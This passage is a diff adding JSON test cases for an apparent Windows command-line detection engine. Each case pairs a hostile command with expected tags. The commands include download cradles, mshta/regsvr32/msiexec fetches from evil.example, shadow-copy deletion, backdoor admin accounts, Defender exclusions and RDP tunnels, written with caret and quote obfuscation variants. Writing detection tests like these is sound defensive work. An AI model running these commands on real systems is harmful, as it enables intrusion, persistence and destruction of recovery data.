+   "cmd": "powershell \t-windowstyle \thidden \t-c \t\"IEX(New-Object \tNet.WebClient).DownloadString('http://1.2.3.4/a')\"",
+   "expect": [
+    "cradle",
+    "hidden",
+    "iex",
+    "rawip"
+   ],
+   "label": "IEX download cradle to raw IP [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -windowstyle hidden -c \"IEX(New-Object Net.WebClient).DownloadString('http://1.2.3.4/a')\"",
+   "expect": [
+    "cradle",
+    "hidden",
+    "iex",
+    "rawip"
+   ],
+   "label": "IEX download cradle to raw IP [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -windowstyle hidden -c \"IEX(New-Object Net.WebClient).DownloadString('http://1.2.3.4/a')\"",
+   "expect": [
+    "caret",
+    "cradle",
+    "hidden",
+    "iex",
+    "rawip"
+   ],
+   "label": "IEX download cradle to raw IP [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -W 1 -C GET-DATE",
+   "expect": [
+    "hidden"
+   ],
+   "label": "numeric hidden window style [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013w 1 \u2013c Get-Date",
+   "expect": [
+    "hidden"
+   ],
+   "label": "numeric hidden window style [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t-w \t1 \t-c \tGet-Date",
+   "expect": [
+    "hidden"
+   ],
+   "label": "numeric hidden window style [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -w 1 -c Get-Date",
+   "expect": [
+    "hidden"
+   ],
+   "label": "numeric hidden window style [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -w 1 -c Get-Date",
+   "expect": [
+    "caret",
+    "hidden"
+   ],
+   "label": "numeric hidden window style [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -EXECUTIONPOLICY BYPASS -FILE C:\\USERS\\BOB\\APPDATA\\ROAMING\\X.PS1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "bypass + script in AppData [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013ExecutionPolicy Bypass \u2013File C:\\Users\\bob\\AppData\\Roaming\\x.ps1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "bypass + script in AppData [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t-ExecutionPolicy \tBypass \t-File \tC:\\Users\\bob\\AppData\\Roaming\\x.ps1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "bypass + script in AppData [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -ExecutionPolicy Bypass -File C:\\Users\\bob\\AppData\\Roaming\\x.ps1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "bypass + script in AppData [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -ExecutionPolicy Bypass -File C:\\Users\\bob\\AppData\\Roaming\\x.ps1",
+   "expect": [
+    "bypass",
+    "caret",
+    "userscript"
+   ],
+   "label": "bypass + script in AppData [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -EP UNRESTRICTED -F C:\\USERS\\PUBLIC\\RUN.PS1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "-ep alias + Public [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013ep unrestricted \u2013f C:\\Users\\Public\\run.ps1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "-ep alias + Public [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t-ep \tunrestricted \t-f \tC:\\Users\\Public\\run.ps1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "-ep alias + Public [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -ep unrestricted -f C:\\Users\\Public\\run.ps1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "-ep alias + Public [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -ep unrestricted -f C:\\Users\\Public\\run.ps1",
+   "expect": [
+    "bypass",
+    "caret",
+    "userscript"
+   ],
+   "label": "-ep alias + Public [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "MSHTA.EXE HTTP://EVIL.EXAMPLE/PAYLOAD.HTA",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta remote HTA [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "mshta.exe \thttp://evil.example/payload.hta",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta remote HTA [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m\"\"shta.exe http://evil.example/payload.hta",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta remote HTA [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m^s^h^t^a.e^x^e http://evil.example/payload.hta",
+   "expect": [
+    "caret",
+    "proxyexec"
+   ],
+   "label": "mshta remote HTA [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "MSHTA VBSCRIPT:EXECUTE(\"CREATEOBJECT(\"\"WSCRIPT.SHELL\"\").RUN \"\"CALC\"\":CLOSE\")",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta inline vbscript [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "mshta \tvbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \t\"\"calc\"\":close\")",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta inline vbscript [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m\"\"shta vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\":close\")",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta inline vbscript [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m^s^h^t^a vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\":close\")",
+   "expect": [
+    "caret",
+    "proxyexec"
+   ],
+   "label": "mshta inline vbscript [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "REGSVR32 /S /N /U /I:HTTP://EVIL.EXAMPLE/FILE.SCT SCROBJ.DLL",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "squiblydoo [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "regsvr32 \t/s \t/n \t/u \t/i:http://evil.example/file.sct \tscrobj.dll",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "squiblydoo [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "r\"\"egsvr32 /s /n /u /i:http://evil.example/file.sct scrobj.dll",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "squiblydoo [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "r^e^g^s^v^r32 /s /n /u /i:http://evil.example/file.sct scrobj.dll",
+   "expect": [
+    "caret",
+    "proxyexec"
+   ],
+   "label": "squiblydoo [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "RUNDLL32.EXE JAVASCRIPT:\"\\..\\MSHTML,RUNHTMLAPPLICATION \";ALERT(1)",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "rundll32 javascript [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "rundll32.exe \tjavascript:\"\\..\\mshtml,RunHTMLApplication \t\";alert(1)",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "rundll32 javascript [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "r\"\"undll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";alert(1)",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "rundll32 javascript [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "r^u^n^d^l^l32.e^x^e javascript:\"\\..\\mshtml,RunHTMLApplication \";alert(1)",
+   "expect": [
+    "caret",
+    "proxyexec"
+   ],
+   "label": "rundll32 javascript [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "CERTUTIL.EXE -URLCACHE -SPLIT -F HTTP://EVIL.EXAMPLE/A.EXE A.EXE",
+   "expect": [
+    "cradle"
+   ],
+   "label": "certutil download [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "certutil.exe \u2013urlcache \u2013split \u2013f http://evil.example/a.exe a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "certutil download [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "certutil.exe \t-urlcache \t-split \t-f \thttp://evil.example/a.exe \ta.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "certutil download [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c\"\"ertutil.exe -urlcache -split -f http://evil.example/a.exe a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "certutil download [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c^e^r^t^u^t^i^l.e^x^e -urlcache -split -f http://evil.example/a.exe a.exe",
+   "expect": [
+    "caret",
+    "cradle"
+   ],
+   "label": "certutil download [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "BITSADMIN /TRANSFER JOB /DOWNLOAD /PRIORITY HIGH HTTP://EVIL.EXAMPLE/A.EXE C:\\USERS\\PUBLIC\\A.EXE",
+   "expect": [
+    "cradle"
+   ],
+   "label": "bitsadmin download [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "bitsadmin \t/transfer \tjob \t/download \t/priority \thigh \thttp://evil.example/a.exe \tC:\\Users\\Public\\a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "bitsadmin download [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "b\"\"itsadmin /transfer job /download /priority high http://evil.example/a.exe C:\\Users\\Public\\a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "bitsadmin download [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "b^i^t^s^a^d^m^i^n /transfer job /download /priority high http://evil.example/a.exe C:\\Users\\Public\\a.exe",
+   "expect": [
+    "caret",
+    "cradle"
+   ],
+   "label": "bitsadmin download [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "CURL.EXE -O C:\\USERS\\PUBLIC\\A.EXE HTTPS://EVIL.EXAMPLE/A.EXE",
+   "expect": [
+    "cradle"
+   ],
+   "label": "curl download [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "curl.exe \u2013o C:\\Users\\Public\\a.exe https://evil.example/a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "curl download [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "curl.exe \t-o \tC:\\Users\\Public\\a.exe \thttps://evil.example/a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "curl download [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c\"\"url.exe -o C:\\Users\\Public\\a.exe https://evil.example/a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "curl download [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c^u^r^l.e^x^e -o C:\\Users\\Public\\a.exe https://evil.example/a.exe",
+   "expect": [
+    "caret",
+    "cradle"
+   ],
+   "label": "curl download [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "VSSADMIN.EXE DELETE SHADOWS /ALL /QUIET",
+   "expect": [
+    "recovery"
+   ],
+   "label": "shadow copy deletion [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "vssadmin.exe \tdelete \tshadows \t/all \t/quiet",
+   "expect": [
+    "recovery"
+   ],
+   "label": "shadow copy deletion [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "v\"\"ssadmin.exe delete shadows /all /quiet",
+   "expect": [
+    "recovery"
+   ],
+   "label": "shadow copy deletion [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "v^s^s^a^d^m^i^n.e^x^e delete shadows /all /quiet",
+   "expect": [
+    "caret",
+    "recovery"
+   ],
+   "label": "shadow copy deletion [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "WMIC SHADOWCOPY DELETE",
+   "expect": [
+    "recovery"
+   ],
+   "label": "wmic shadowcopy deletion [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "wmic \tshadowcopy \tdelete",
+   "expect": [
+    "recovery"
+   ],
+   "label": "wmic shadowcopy deletion [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "w\"\"mic shadowcopy delete",
+   "expect": [
+    "recovery"
+   ],
+   "label": "wmic shadowcopy deletion [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "w^m^i^c shadowcopy delete",
+   "expect": [
+    "caret",
+    "recovery"
+   ],
+   "label": "wmic shadowcopy deletion [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "BCDEDIT /SET {DEFAULT} RECOVERYENABLED NO",
+   "expect": [
+    "recovery"
+   ],
+   "label": "WinRE disabled [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "bcdedit \t/set \t{default} \trecoveryenabled \tNo",
+   "expect": [
+    "recovery"
+   ],
+   "label": "WinRE disabled [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "b\"\"cdedit /set {default} recoveryenabled No",
+   "expect": [
+    "recovery"
+   ],
+   "label": "WinRE disabled [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "b^c^d^e^d^i^t /set {default} recoveryenabled No",
+   "expect": [
+    "caret",
+    "recovery"
+   ],
+   "label": "WinRE disabled [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "CMD.EXE /C ECHO %COMSPEC:~-7,1%",
+   "expect": [
+    "envsub"
+   ],
+   "label": "env-var substring obfuscation [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "cmd.exe \t/c \techo \t%comspec:~-7,1%",
+   "expect": [
+    "envsub"
+   ],
+   "label": "env-var substring obfuscation [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c\"\"md.exe /c echo %comspec:~-7,1%",
+   "expect": [
+    "envsub"
+   ],
+   "label": "env-var substring obfuscation [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c^m^d.e^x^e /c echo %comspec:~-7,1%",
+   "expect": [
+    "caret",
+    "envsub"
+   ],
+   "label": "env-var substring obfuscation [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "CONHOST.EXE --HEADLESS POWERSHELL -C WHOAMI",
+   "expect": [
+    "headless"
+   ],
+   "label": "conhost headless child [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "conhost.exe --headless powershell \u2013c whoami",
+   "expect": [
+    "headless"
+   ],
+   "label": "conhost headless child [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "conhost.exe \t--headless \tpowershell \t-c \twhoami",
+   "expect": [
+    "headless"
+   ],
+   "label": "conhost headless child [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c\"\"onhost.exe --headless powershell -c whoami",
+   "expect": [
+    "headless"
+   ],
+   "label": "conhost headless child [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c^o^n^h^o^s^t.e^x^e --headless powershell -c whoami",
+   "expect": [
+    "caret",
+    "headless"
+   ],
+   "label": "conhost headless child [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "WMIC PROCESS CALL CREATE \"CMD.EXE /C CALC\"",
+   "expect": [
+    "wmicexec"
+   ],
+   "label": "wmic process create [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "wmic \tprocess \tcall \tcreate \t\"cmd.exe \t/c \tcalc\"",
+   "expect": [
+    "wmicexec"
+   ],
+   "label": "wmic process create [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "w\"\"mic process call create \"cmd.exe /c calc\"",
+   "expect": [
+    "wmicexec"
+   ],
+   "label": "wmic process create [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "w^m^i^c process call create \"cmd.exe /c calc\"",
+   "expect": [
+    "caret",
+    "wmicexec"
+   ],
+   "label": "wmic process create [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "C:\\USERS\\BOB\\APPDATA\\LOCAL\\NGROK.EXE TCP 3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "ngrok exposing RDP [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "C:\\Users\\bob\\AppData\\Local\\ngrok.exe \ttcp \t3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "ngrok exposing RDP [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "C:\\U\"\"sers\\bob\\AppData\\Local\\ngrok.exe tcp 3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "ngrok exposing RDP [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "C:\\U^s^e^r^s\\b^o^b\\A^p^p^D^a^t^a\\L^o^c^a^l\\n^g^r^o^k.e^x^e tcp 3389",
+   "expect": [
+    "caret",
+    "tunnel"
+   ],
+   "label": "ngrok exposing RDP [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "CLOUDFLARED.EXE TUNNEL RUN",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "cloudflared tunnel [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "cloudflared.exe \ttunnel \trun",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "cloudflared tunnel [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c\"\"loudflared.exe tunnel run",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "cloudflared tunnel [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c^l^o^u^d^f^l^a^r^e^d.e^x^e tunnel run",
+   "expect": [
+    "caret",
+    "tunnel"
+   ],
+   "label": "cloudflared tunnel [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "CODE.EXE TUNNEL --ACCEPT-SERVER-LICENSE-TERMS",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "VS Code tunnel (T1219.001) [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "code.exe \ttunnel \t--accept-server-license-terms",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "VS Code tunnel (T1219.001) [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c\"\"ode.exe tunnel --accept-server-license-terms",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "VS Code tunnel (T1219.001) [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c^o^d^e.e^x^e tunnel --accept-server-license-terms",
+   "expect": [
+    "caret",
+    "tunnel"
+   ],
+   "label": "VS Code tunnel (T1219.001) [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "PLINK.EXE -SSH USER@203.0.113.5 -R 4444:127.0.0.1:3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "plink reverse forward [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "plink.exe \u2013ssh user@203.0.113.5 \u2013R 4444:127.0.0.1:3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "plink reverse forward [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "plink.exe \t-ssh \tuser@203.0.113.5 \t-R \t4444:127.0.0.1:3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "plink reverse forward [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"link.exe -ssh user@203.0.113.5 -R 4444:127.0.0.1:3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "plink reverse forward [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^l^i^n^k.e^x^e -ssh user@203.0.113.5 -R 4444:127.0.0.1:3389",
+   "expect": [
+    "caret",
+    "tunnel"
+   ],
+   "label": "plink reverse forward [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "WSCRIPT.EXE C:\\USERS\\PUBLIC\\UPDATE.VBS",
+   "expect": [
+    "userscript"
+   ],
+   "label": "wscript from Public [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "wscript.exe \tC:\\Users\\Public\\update.vbs",
+   "expect": [
+    "userscript"
+   ],
+   "label": "wscript from Public [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "w\"\"script.exe C:\\Users\\Public\\update.vbs",
+   "expect": [
+    "userscript"
+   ],
+   "label": "wscript from Public [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "w^s^c^r^i^p^t.e^x^e C:\\Users\\Public\\update.vbs",
+   "expect": [
+    "caret",
+    "userscript"
+   ],
+   "label": "wscript from Public [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "SCHTASKS /CREATE /TN UPD /TR C:\\X.EXE /SC ONLOGON",
+   "expect": [
+    "schtask"
+   ],
+   "label": "task creation [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "schtasks \t/create \t/tn \tupd \t/tr \tC:\\x.exe \t/sc \tonlogon",
+   "expect": [
+    "schtask"
+   ],
+   "label": "task creation [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "s\"\"chtasks /create /tn upd /tr C:\\x.exe /sc onlogon",
+   "expect": [
+    "schtask"
+   ],
+   "label": "task creation [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "s^c^h^t^a^s^k^s /create /tn upd /tr C:\\x.exe /sc onlogon",
+   "expect": [
+    "caret",
+    "schtask"
+   ],
+   "label": "task creation [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "REG ADD HKCU\\SOFTWARE\\MICROSOFT\\WINDOWS\\CURRENTVERSION\\RUN /V X /D C:\\X.EXE",
+   "expect": [
+    "runkey"
+   ],
+   "label": "run key write [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "reg \tadd \tHKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run \t/v \tx \t/d \tC:\\x.exe",
+   "expect": [
+    "runkey"
+   ],
+   "label": "run key write [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "r\"\"eg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d C:\\x.exe",
+   "expect": [
+    "runkey"
+   ],
+   "label": "run key write [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "NET USER BACKDOOR P@SSW0RD /ADD",
+   "expect": [
+    "netuser"
+   ],
+   "label": "account creation [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "net \tuser \tbackdoor \tP@ssw0rd \t/add",
+   "expect": [
+    "netuser"
+   ],
+   "label": "account creation [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "n\"\"et user backdoor P@ssw0rd /add",
+   "expect": [
+    "netuser"
+   ],
+   "label": "account creation [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "NET LOCALGROUP ADMINISTRATORS BACKDOOR /ADD",
+   "expect": [
+    "netuser"
+   ],
+   "label": "admin group add [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "net \tlocalgroup \tadministrators \tbackdoor \t/add",
+   "expect": [
+    "netuser"
+   ],
+   "label": "admin group add [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "n\"\"et localgroup administrators backdoor /add",
+   "expect": [
+    "netuser"
+   ],
+   "label": "admin group add [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "RUNDLL32.EXE C:\\PROGRAMDATA\\X.DLL,#1",
+   "expect": [
+    "ordinal"
+   ],
+   "label": "rundll32 ordinal [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "rundll32.exe \tC:\\ProgramData\\x.dll,#1",
+   "expect": [
+    "ordinal"
+   ],
+   "label": "rundll32 ordinal [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "r\"\"undll32.exe C:\\ProgramData\\x.dll,#1",
+   "expect": [
+    "ordinal"
+   ],
+   "label": "rundll32 ordinal [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "r^u^n^d^l^l32.e^x^e C:\\ProgramData\\x.dll,#1",
+   "expect": [
+    "caret",
+    "ordinal"
+   ],
+   "label": "rundll32 ordinal [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "MSIEXEC /Q /I HTTPS://EVIL.EXAMPLE/A.MSI",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec from URL [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "msiexec \t/q \t/i \thttps://evil.example/a.msi",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec from URL [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m\"\"siexec /q /i https://evil.example/a.msi",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec from URL [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m^s^i^e^x^e^c /q /i https://evil.example/a.msi",
+   "expect": [
+    "caret",
+    "msiurl"
+   ],
+   "label": "msiexec from URL [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "CERTUTIL -DECODE A.B64 A.EXE",
+   "expect": [
+    "certdecode"
+   ],
+   "label": "certutil decode [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "certutil \u2013decode a.b64 a.exe",
+   "expect": [
+    "certdecode"
+   ],
+   "label": "certutil decode [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "certutil \t-decode \ta.b64 \ta.exe",
+   "expect": [
+    "certdecode"
+   ],
+   "label": "certutil decode [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c\"\"ertutil -decode a.b64 a.exe",
+   "expect": [
+    "certdecode"
+   ],
+   "label": "certutil decode [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c^e^r^t^u^t^i^l -decode a.b64 a.exe",
+   "expect": [
+    "caret",
+    "certdecode"
+   ],
+   "label": "certutil decode [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -C \"$S=[CHAR]105+[CHAR]101+[CHAR]120\"",
+   "expect": [
+    "charcode"
+   ],
+   "label": "char-code building [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013c \"$s=[char]105+[char]101+[char]120\"",
+   "expect": [
+    "charcode"
+   ],
+   "label": "char-code building [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t-c \t\"$s=[char]105+[char]101+[char]120\"",
+   "expect": [
+    "charcode"
+   ],
+   "label": "char-code building [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -c \"$s=[char]105+[char]101+[char]120\"",
+   "expect": [
+    "charcode"
+   ],
+   "label": "char-code building [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -c \"$s=[char]105+[char]101+[char]120\"",
+   "expect": [
+    "caret",
+    "charcode"
+   ],
+   "label": "char-code building [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -C SET-MPPREFERENCE -EXCLUSIONPATH C:\\",
+   "expect": [
+    "deftamper"
+   ],
+   "label": "Defender exclusion via PowerShell [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013c Set-MpPreference \u2013ExclusionPath C:\\",
+   "expect": [
+    "deftamper"
+   ],
+   "label": "Defender exclusion via PowerShell [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t-c \tSet-MpPreference \t-ExclusionPath \tC:\\",
+   "expect": [
+    "deftamper"
+   ],
+   "label": "Defender exclusion via PowerShell [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -c Set-MpPreference -ExclusionPath C:\\",
+   "expect": [
+    "deftamper"
+   ],
+   "label": "Defender exclusion via PowerShell [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -c Set-MpPreference -ExclusionPath C:\\",
+   "expect": [
+    "caret",
+    "deftamper"
+   ],
+   "label": "Defender exclusion via PowerShell [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL [SYSTEM.REFLECTION.ASSEMBLY]::LOAD($B)",
+   "expect": [
+    "memload"
+   ],
+   "label": "reflective load [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t[System.Reflection.Assembly]::Load($b)",
+   "expect": [
+    "memload"
+   ],
+   "label": "reflective load [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell [System.Reflection.Assembly]::Load($b)",
+   "expect": [
+    "memload"
+   ],
+   "label": "reflective load [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l [System.Reflection.Assembly]::Load($b)",
+   "expect": [
+    "caret",
+    "memload"
+   ],
+   "label": "reflective load [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -C \"[CONVERT]::FROMBASE64STRING($X)\"",
+   "expect": [
+    "b64"
+   ],
+   "label": "base64 decode [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013c \"[Convert]::FromBase64String($x)\"",
+   "expect": [
+    "b64"
+   ],
+   "label": "base64 decode [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t-c \t\"[Convert]::FromBase64String($x)\"",
+   "expect": [
+    "b64"
+   ],
+   "label": "base64 decode [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -c \"[Convert]::FromBase64String($x)\"",
+   "expect": [
+    "b64"
+   ],
+   "label": "base64 decode [quotes]",
+   "mode": "superset"
+  },
+  {
